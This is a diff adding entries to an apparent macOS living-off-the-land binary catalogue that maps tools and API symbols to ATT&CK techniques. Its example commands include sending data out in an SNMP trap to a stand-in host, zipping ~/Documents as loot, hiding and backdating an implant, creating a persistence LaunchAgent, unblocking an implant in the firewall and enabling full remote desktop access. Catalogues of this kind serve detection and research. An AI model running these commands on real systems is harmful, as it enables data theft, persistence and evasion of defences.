@@ -14,7 +14,7 @@
 # from them. A note's `privilege` is the lowest privilege needed for the abuse in `abuse`.
 
 [meta]
-version = "2026.11.02"
+version = "2026.11.28"
 platform = "macOS"
 
 [techniques]
@@ -26,6 +26,7 @@ platform = "macOS"
 "T1018" = { name = "Remote System Discovery", tactics = ["Discovery"] }
 "T1021.002" = { name = "Remote Services: SMB/Windows Admin Shares", tactics = ["Lateral Movement"] }
 "T1021.004" = { name = "Remote Services: SSH", tactics = ["Lateral Movement"] }
+"T1021.005" = { name = "Remote Services: VNC", tactics = ["Lateral Movement"] }
 "T1027" = { name = "Obfuscated Files or Information", tactics = ["Defense Evasion"] }
 "T1033" = { name = "System Owner/User Discovery", tactics = ["Discovery"] }
 "T1037.002" = { name = "Boot or Logon Initialization Scripts: Login Hook", tactics = ["Persistence", "Privilege Escalation"] }
@@ -47,6 +48,7 @@ platform = "macOS"
 "T1069.001" = { name = "Permission Groups Discovery: Local Groups", tactics = ["Discovery"] }
 "T1069.002" = { name = "Permission Groups Discovery: Domain Groups", tactics = ["Discovery"] }
 "T1070.002" = { name = "Indicator Removal: Clear Linux or Mac System Logs", tactics = ["Defense Evasion"] }
+"T1070.004" = { name = "Indicator Removal: File Deletion", tactics = ["Defense Evasion"] }
 "T1070.006" = { name = "Indicator Removal: Timestomp", tactics = ["Defense Evasion"] }
 "T1071.001" = { name = "Application Layer Protocol: Web Protocols", tactics = ["Command and Control"] }
 "T1071.004" = { name = "Application Layer Protocol: DNS", tactics = ["Command and Control"] }
@@ -140,16 +142,17 @@ libraries = ["libcurl"]
 [[capability]]
 id = "connects-network"
 title = "Opens network connections"
-summary = "Uses a socket or Network framework connect API."
+summary = "Uses a socket, UDP datagram, Net-SNMP client or Network framework connect API."
 techniques = ["T1095", "T1048"]
-symbols = ["_connect", "_nw_connection_create", "_CFStreamCreatePairWithSocketToHost"]
+symbols = ["_connect", "_sendto", "_recvfrom", "_nw_connection_create", "_CFStreamCreatePairWithSocketToHost", "_netsnmp_transport_open_client", "_snmp_send"]
+libraries = ["libnetsnmp"]
 
 [[capability]]
 id = "listens-network"
 title = "Listens for network connections"
-summary = "Uses listen/accept or a Network framework listener API."
+summary = "Uses listen/accept, Net-SNMP server or a Network framework listener API."
 techniques = ["T1095"]
-symbols = ["_listen", "_accept", "_nw_listener_create", "_nw_listener_create_with_port"]
+symbols = ["_listen", "_accept", "_nw_listener_create", "_nw_listener_create_with_port", "_netsnmp_transport_open_server"]
 
 [[capability]]
 id = "reads-keychain"
@@ -246,9 +249,10 @@ symbols = ["_TCCAccessReset", "_TCCAccessResetForBundle", "_TCCAccessSetForBundl
 [[capability]]
 id = "lists-processes"
 title = "Lists processes"
-summary = "Enumerates process IDs with libproc."
+summary = "Enumerates processes with libproc or libsysmon."
 techniques = ["T1057"]
-symbols = ["_proc_listpids", "_proc_listallpids"]
+symbols = ["_proc_listpids", "_proc_listallpids", "_sysmon_request_execute"]
+libraries = ["libsysmon"]
 
 [[capability]]
 id = "gets-task-ports"
@@ -260,9 +264,19 @@ symbols = ["_task_for_pid"]
 [[capability]]
 id = "manages-accounts"
 title = "Reads or changes directory records"
-summary = "Uses Open Directory or the DirectoryService API on user and group records."
+summary = "Uses Open Directory (C or Objective-C) or the DirectoryService API on user and group records."
 techniques = ["T1087.001", "T1069.001", "T1136.001"]
-symbols = ["_ODQueryCreateWithNode", "_ODNodeCreateWithName", "_ODRecordSetValue", "_dsOpenDirService"]
+symbols = [
+  "_ODQueryCreateWithNode",
+  "_ODNodeCreateWithName",
+  "_ODNodeCreateWithNodeType",
+  "_ODRecordSetValue",
+  "_OBJC_CLASS_$_ODNode",
+  "_OBJC_CLASS_$_ODQuery",
+  "_OBJC_CLASS_$_ODSession",
+  "_dsOpenDirService",
+]
+libraries = ["OpenDirectoryConfig"]
 
 [[capability]]
 id = "reads-network-config"
@@ -270,6 +284,41 @@ title = "Reads network configuration"
 summary = "Uses SystemConfiguration to read interfaces, DNS or proxy settings."
 techniques = ["T1016"]
 symbols = ["_SCDynamicStoreCopyValue", "_SCNetworkInterfaceCopyAll", "_SCDynamicStoreCopyProxies"]
+
+[[capability]]
+id = "discovers-bonjour"
+title = "Discovers Bonjour services"
+summary = "Queries mDNS/DNS-SD via dns_sd to browse or resolve network services."
+techniques = ["T1046", "T1018"]
+symbols = ["_DNSServiceBrowse", "_DNSServiceResolve", "_DNSServiceQueryRecord"]
+
+[[capability]]
+id = "modifies-file-flags"
+title = "Changes BSD file flags"
+summary = "Calls chflags to alter BSD file flags such as hidden or immutable."
+techniques = ["T1564.001", "T1222.002"]
+symbols = ["_chflags", "_lchflags"]
+
+[[capability]]
+id = "queries-iokit-registry"
+title = "Queries the I/O Kit registry"
+summary = "Walks the I/O Registry from its root entry, exposing hardware, serials and virtual devices."
+techniques = ["T1082", "T1497.001", "T1120"]
+symbols = ["_IORegistryGetRootEntry"]
+
+[[capability]]
+id = "reads-login-history"
+title = "Reads login history"
+summary = "Reads utmpx/wtmp login accounting records."
+techniques = ["T1033"]
+symbols = ["_getutxent_wtmp"]
+
+[[capability]]
+id = "edits-plists"
+title = "Serializes property lists"
+summary = "Uses NSPropertyListSerialization to read, convert or rewrite plist files."
+techniques = ["T1647"]
+symbols = ["_OBJC_CLASS_$_NSPropertyListSerialization"]
 
 [[capability]]
 id = "signs-code"
@@ -1637,3 +1686,321 @@ abuse = "-p prints firmware variables (boot-args, recent volumes); as root it se
 title = "Read firmware variables"
 command = "nvram -p"
 explanation = "Prints firmware variables such as boot-args and recent volumes; as root it can set them."
+
+[[note]]
+name = "fdesetup"
+paths = ["/usr/bin/fdesetup"]
+techniques = ["T1082", "T1486", "T1490"]
+privilege = "user"
+abuse = "Reports FileVault disk encryption state as any user; as root lists FileVault-enabled users, adds or removes recovery keys, or disables FileVault."
+
+[[note.example]]
+title = "Check FileVault encryption status"
+command = "fdesetup status"
+explanation = "Reports whether FileVault is enabled on the boot volume without needing root."
+
+[[note.example]]
+title = "List FileVault-enabled users"
+command = "fdesetup list"
+explanation = "As root, lists local accounts authorised to unlock the encrypted volume."
+privilege = "root"
+
+[[note]]
+name = "mdutil"
+paths = ["/usr/bin/mdutil"]
+techniques = ["T1562.001"]
+privilege = "root"
+abuse = "Disables Spotlight indexing (-i off) or erases the index (-E) on a volume so dropped files do not surface in Spotlight queries."
+
+[[note.example]]
+title = "Disable Spotlight indexing on a volume"
+command = "mdutil -i off /"
+explanation = "Turns off Spotlight indexing for the target volume so new payloads are not indexed."
+privilege = "root"
+
+[[note]]
+name = "mdls"
+paths = ["/usr/bin/mdls"]
+techniques = ["T1083", "T1005"]
+privilege = "user"
+abuse = "Dumps Spotlight metadata attributes for any file, including download origins (kMDItemWhereFroms), authors and document titles without opening it."
+
+[[note.example]]
+title = "Inspect download origin metadata"
+command = "mdls -name kMDItemWhereFroms ~/Downloads/document.pdf"
+explanation = "Reads the Spotlight metadata attributes recorded for a file, revealing where it was downloaded from."
+
+[[note]]
+name = "notifyutil"
+paths = ["/usr/bin/notifyutil"]
+techniques = ["T1082"]
+privilege = "user"
+abuse = "Watches (-w) and posts (-p) Darwin system notifications, letting scripts observe lock, wake or network state changes and trigger notification listeners."
+
+[[note.example]]
+title = "Watch a Darwin system notification"
+command = "notifyutil -w com.apple.screenIsLocked"
+explanation = "Waits for a Darwin notification key to fire, useful for timing actions when a user locks or unlocks the screen."
+
+[[note]]
+name = "odutil"
+paths = ["/usr/bin/odutil"]
+techniques = ["T1087.001", "T1082"]
+privilege = "user"
+abuse = "Inspects Open Directory nodes, modules and active sessions to map local and domain directory bindings."
+
+[[note.example]]
+title = "List configured Open Directory nodes"
+command = "odutil show nodenames"
+explanation = "Prints local and network directory nodes registered with opendirectoryd."
+
+[[note]]
+name = "pbcopy"
+paths = ["/usr/bin/pbcopy"]
+techniques = ["T1115"]
+privilege = "user"
+abuse = "Writes stdin directly into the macOS clipboard, allowing clipboard hijacking or silent clearing of copied data."
+
+[[note.example]]
+title = "Replace the clipboard contents"
+command = "printf '%s' 'replacement' | pbcopy"
+explanation = "Overwrites the current user's general pasteboard from stdin."
+
+[[note]]
+name = "pluginkit"
+paths = ["/usr/bin/pluginkit"]
+techniques = ["T1518", "T1562.001"]
+privilege = "user"
+abuse = "Lists installed App Extensions (-m -v) and enables or disables them (-e use / -e ignore), revealing or suppressing Finder and security extensions."
+
+[[note.example]]
+title = "List registered app extensions"
+command = "pluginkit -m -v"
+explanation = "Enumerates every registered macOS extension along with its bundle identifier and path."
+
+[[note.example]]
+title = "Disable a registered extension"
+command = "pluginkit -e ignore -i com.vendor.extension"
+explanation = "Marks an extension ignored for the current user."
+
+[[note]]
+name = "pmset"
+paths = ["/usr/bin/pmset"]
+techniques = ["T1082", "T1562.001"]
+privilege = "user"
+abuse = "Reads power settings and active assertions; as root disables sleep or schedules automatic wake events so a Mac stays reachable."
+
+[[note.example]]
+title = "Inspect power settings and scheduled wakes"
+command = "pmset -g custom; pmset -g sched"
+explanation = "Shows sleep timers and scheduled power events without root."
+
+[[note.example]]
+title = "Prevent the Mac from sleeping"
+command = "pmset -a disablesleep 1"
+explanation = "As root, disables system sleep so remote access or long-running tasks are not interrupted."
+privilege = "root"
+
+[[note]]
+name = "safaridriver"
+paths = ["/usr/bin/safaridriver"]
+techniques = ["T1059", "T1217"]
+privilege = "user"
+abuse = "Starts a local WebDriver server for Safari when Remote Automation is enabled, allowing scripted browser interaction and page collection."
+
+[[note.example]]
+title = "Start a Safari WebDriver listener"
+command = "safaridriver -p 4444"
+explanation = "Exposes a local WebDriver endpoint that automates Safari sessions once Remote Automation is turned on."
+
+[[note]]
+name = "kextstat"
+paths = ["/usr/sbin/kextstat"]
+techniques = ["T1518.001", "T1497.001"]
+privilege = "user"
+abuse = "Lists loaded kernel extensions without root, revealing installed security drivers and hypervisor guest additions."
+
+[[note.example]]
+title = "List non-Apple loaded kernel extensions"
+command = "kextstat | grep -v com.apple"
+explanation = "Filters loaded kexts to third-party kernel drivers such as security products and VM guest drivers."
+
+[[note]]
+name = "dsexport"
+paths = ["/usr/bin/dsexport"]
+techniques = ["T1087.001", "T1087.002"]
+privilege = "user"
+abuse = "Exports Open Directory user, group or computer records to a delimited file for bulk account discovery."
+
+[[note.example]]
+title = "Export all local user records"
+command = "dsexport /tmp/users.out /Local/Default dsRecTypeStandard:Users"
+explanation = "Dumps every local user record from Open Directory into a flat file."
+
+[[note]]
+name = "snmptrap"
+paths = ["/usr/bin/snmptrap"]
+techniques = ["T1048"]
+privilege = "user"
+abuse = "Sends SNMP trap datagrams over UDP/162, which can carry small encoded payloads out over an uncommon management protocol."
+
+[[note.example]]
+title = "Send data inside an SNMP trap"
+command = "snmptrap -v 2c -c public host.example '' 1.3.6.1.4.1.8072.2.3.0.1 1.3.6.1.4.1.8072.2.3.2.1 s 'payload'"
+explanation = "Transmits an arbitrary string inside a UDP SNMPv2c trap to a remote collector."
+
+[[note]]
+name = "streamzip"
+paths = ["/usr/bin/streamzip"]
+techniques = ["T1560.001"]
+privilege = "user"
+abuse = "Compresses stdin into a zip stream on the fly, letting pipelines archive collected data directly into stdout without staging an intermediate file."
+
+[[note.example]]
+title = "Archive stdin directly into a zip file"
+command = "tar -cf - ~/Documents | streamzip -zipfile /tmp/loot.zip"
+explanation = "Wraps piped data into a zip archive in a single streaming pass."
+
+[[note]]
+name = "funzip"
+paths = ["/usr/bin/funzip"]
+techniques = ["T1140", "T1560.001"]
+privilege = "user"
+abuse = "Extracts the first entry of a zip or gzip stream directly to stdout (supporting -password for encrypted archives), enabling in-memory payload unpacking."
+
+[[note.example]]
+title = "Unpack a password-protected zip to stdout"
+command = "funzip -PASS /tmp/payload.zip > /tmp/payload"
+explanation = "Decrypts and decompresses the first archive entry directly from disk or stdin."
+
+[[note]]
+name = "textutil"
+paths = ["/usr/bin/textutil"]
+techniques = ["T1005"]
+privilege = "user"
+abuse = "Converts .doc, .docx, .rtf, .rtfd, .html and .webarchive files to plain text on stdout for bulk document scraping without opening an office suite."
+
+[[note.example]]
+title = "Extract plain text from a Word document"
+command = "textutil -convert txt -stdout ~/Documents/plan.docx"
+explanation = "Converts a rich document format to plain text on stdout so it can be searched or collected from the shell."
+
+[[note]]
+name = "trash"
+paths = ["/usr/bin/trash"]
+techniques = ["T1070.004"]
+privilege = "user"
+abuse = "Moves files to the user's Trash using macOS Finder semantics rather than unlinking them directly with rm."
+
+[[note.example]]
+title = "Move staged artifacts to Trash"
+command = "trash /tmp/staged.zip"
+explanation = "Deletes a staged file through the system Trash utility instead of rm."
+
+[[note]]
+name = "GetFileInfo"
+paths = ["/usr/bin/GetFileInfo"]
+techniques = ["T1083", "T1082"]
+privilege = "user"
+abuse = "Developer-tools shim. With Command Line Tools installed, inspects HFS/APFS metadata including creation dates, Finder visibility attributes and type/creator codes."
+
+[[note.example]]
+title = "Inspect file timestamps and Finder attributes"
+command = "GetFileInfo /tmp/implant"
+explanation = "Prints creation/modification dates and Finder attribute bits such as invisible (v/V)."
+
+[[note]]
+name = "SetFile"
+paths = ["/usr/bin/SetFile"]
+techniques = ["T1564.001", "T1070.006"]
+privilege = "user"
+abuse = "Developer-tools shim. With Command Line Tools installed, hides files from Finder (-a V) and rewrites creation (-d) and modification (-m) timestamps."
+
+[[note.example]]
+title = "Hide a file from Finder and backdate creation time"
+command = "SetFile -a V -d '01/01/2025 00:00:00' /tmp/implant"
+explanation = "Marks a file invisible in Finder and rewrites its creation timestamp."
+
+[[note]]
+name = "PlistBuddy"
+paths = ["/usr/libexec/PlistBuddy"]
+techniques = ["T1647", "T1543.001"]
+privilege = "user"
+abuse = "Stock helper outside PATH that reads, creates and mutates nested property-list keys and arrays in place, commonly used to craft or tamper with LaunchAgents and Info.plist files."
+
+[[note.example]]
+title = "Create a LaunchAgent plist in place"
+command = "/usr/libexec/PlistBuddy -c 'Add :Label string com.example.agent' -c 'Add :ProgramArguments array' -c 'Add :ProgramArguments:0 string /tmp/implant' ~/Library/LaunchAgents/com.example.agent.plist"
+explanation = "Builds or edits nested plist keys directly without rewriting an entire XML document by hand."
+
+[[note]]
+name = "socketfilterfw"
+paths = ["/usr/libexec/ApplicationFirewall/socketfilterfw"]
+techniques = ["T1562.004", "T1518.001"]
+privilege = "user"
+abuse = "Controls the macOS Application Firewall (ALF). Any user can query state and allowed apps; as root it disables the firewall or unblocks an implant."
+
+[[note.example]]
+title = "Check Application Firewall state and allowed apps"
+command = "/usr/libexec/ApplicationFirewall/socketfilterfw --getglobalstate --listapps"
+explanation = "Reports whether the Application Firewall is enabled and lists applications with explicit firewall rules."
+
+[[note.example]]
+title = "Unblock an executable in the Application Firewall"
+command = "/usr/libexec/ApplicationFirewall/socketfilterfw --add /tmp/implant --unblockapp /tmp/implant"
+explanation = "As root, adds a firewall allow rule for a chosen binary (or use --setglobalstate off to disable ALF)."
+privilege = "root"
+
+[[note]]
+name = "jsc"
+paths = ["/System/Library/Frameworks/JavaScriptCore.framework/Versions/Current/Helpers/jsc"]
+techniques = ["T1059.007"]
+privilege = "user"
+abuse = "Standalone JavaScriptCore command-line engine inside JavaScriptCore.framework; evaluates JavaScript directly outside osascript and browsers."
+
+[[note.example]]
+title = "Run inline JavaScript with JavaScriptCore"
+command = "/System/Library/Frameworks/JavaScriptCore.framework/Versions/Current/Helpers/jsc -e 'print(\"executed\")'"
+explanation = "Executes JavaScript directly through Apple's signed JavaScriptCore helper binary."
+
+[[note]]
+name = "lsregister"
+paths = ["/System/Library/Frameworks/CoreServices.framework/Versions/A/Frameworks/LaunchServices.framework/Versions/A/Support/lsregister"]
+techniques = ["T1518", "T1083"]
+privilege = "user"
+abuse = "Queries and updates the Launch Services database: -dump enumerates every registered app bundle, URL scheme and document handler, and -f registers a dropped app bundle."
+
+[[note.example]]
+title = "Dump all registered apps and URL handlers"
+command = "/System/Library/Frameworks/CoreServices.framework/Versions/A/Frameworks/LaunchServices.framework/Versions/A/Support/lsregister -dump"
+explanation = "Lists every application bundle, bundle ID, path and URL scheme known to Launch Services."
+
+[[note.example]]
+title = "Register a dropped app bundle"
+command = "/System/Library/Frameworks/CoreServices.framework/Versions/A/Frameworks/LaunchServices.framework/Versions/A/Support/lsregister -f /tmp/Payload.app"
+explanation = "Registers a bundle and its custom URL schemes with Launch Services without opening it in Finder."
+
+[[note]]
+name = "kickstart"
+paths = ["/System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart"]
+techniques = ["T1021.005", "T1098"]
+privilege = "root"
+abuse = "Configures Apple Remote Desktop (ARD) and VNC screen sharing; as root enables remote management and grants access privileges to chosen users."
+
+[[note.example]]
+title = "Enable Apple Remote Desktop for a user"
+command = "/System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart -activate -configure -access -on -users admin -privs -all -restart -agent"
+explanation = "As root, activates ARDAgent and grants full remote management access to a specified account."
+privilege = "root"
+
+[[note]]
+name = "Script Editor"
+paths = ["/System/Applications/Utilities/Script Editor.app/Contents/MacOS/Script Editor"]
+techniques = ["T1059.002", "T1059.007"]
+privilege = "user"
+abuse = "Apple's signed Script Editor application binary; compiles and runs AppleScript and JavaScript for Automation under the com.apple.ScriptEditor2 signing identity and its TCC entitlements."
+
+[[note.example]]
+title = "Open a script in Script Editor"
+command = '"/System/Applications/Utilities/Script Editor.app/Contents/MacOS/Script Editor" /tmp/payload.scpt'
+explanation = "Launches the signed Script Editor binary directly against a local AppleScript or JXA file."
